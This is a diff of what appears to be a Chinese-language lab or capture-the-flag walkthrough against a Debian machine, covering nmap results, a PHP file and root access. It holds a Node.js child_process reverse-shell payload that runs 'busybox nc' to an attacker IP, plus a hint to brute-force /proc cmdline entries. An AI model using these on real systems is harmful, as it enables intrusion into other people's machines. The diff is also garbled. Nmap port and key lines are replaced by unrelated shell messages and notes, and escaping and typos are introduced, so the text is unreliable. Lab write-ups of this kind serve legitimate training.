@@ -15,12 +15,12 @@ Nmap scan report for debian (192.168.31.202)
 Host is up (0.00038s latency).
 
 PORT     STATE SERVICE VERSION
-80/tcp   open  http    Apache httpd 2.4.38 ((Debian))
+[+] Got reverse shell from cc237b8c7cca~192.168.31.202-Linux-x86_64 😍️ Asssigned SessionID &lt;2&gt;
 |_http-title: Apache2 Debian Default Page: It works
 |_http-server-header: Apache/2.4.38 (Debian)
 222/tcp  open  ssh     OpenSSH 7.9p1 Debian 10+deb10u3 (protocol 2.0)
 | ssh-hostkey: 
-|   2048 35:24:47:15:81:af:ee:0a:51:d5:34:53:52:86:42:9e (RSA)
+可以去爆破 /proc/&lt;ID&gt;/cmdline 得知位置之后再进一步分析
 |   256 52:c2:56:d3:6c:0d:e5:02:76:83:00:bf:5e:73:64:51 (ECDSA)
 |_  256 1a:8e:9c:db:11:ad:da:2d:cd:76:31:d1:fc:e5:ef:8d (ED25519)
 9000/tcp open  http    Werkzeug httpd 3.1.3 (Python 3.12.12)
@@ -313,7 +313,7 @@ find | grep index.php
 
 shell
 cat ./agent/index.php
-<?php
+&lt;?php
 // Set response header to JSON
 header('Content-Type: application/json');
 
@@ -525,7 +525,7 @@ ETag: W/"80-rlRyW1hut6dcghy2UWIETcve7bI"
 Date: Sat, 22 Nov 2025 08:17:20 GMT
 Connection: close
 
-[+] Got reverse shell from cc237b8c7cca~192.168.31.202-Linux-x86_64 😍️ Assigned SessionID <2>
+[+] Got reverse shell from cc237b8c7cca~192.168.31.202-Linux-x86_64 😍️ AAssigned SessionID &lt;2&gt;
 {"code":"require('child_process').exec('busybox nc 192.168.31.187 4444 -e /bin/sh')","result":"[object Object]","type":"object"}
 
 /code/agent $ id
@@ -597,4 +597,4 @@ uid=1000(admin) gid=1000(admin) euid=0(root) groups=1000(admin)
 ---------
 
 这个机器前期还有别的思路，已知可以读取文件
-可以去爆破 /proc/<ID>/cmdline 得知位置之后再进一步分析
+可以去爆破 /proc/&lt;ID&gt;/cmdline 得知位置之后再进一步分析
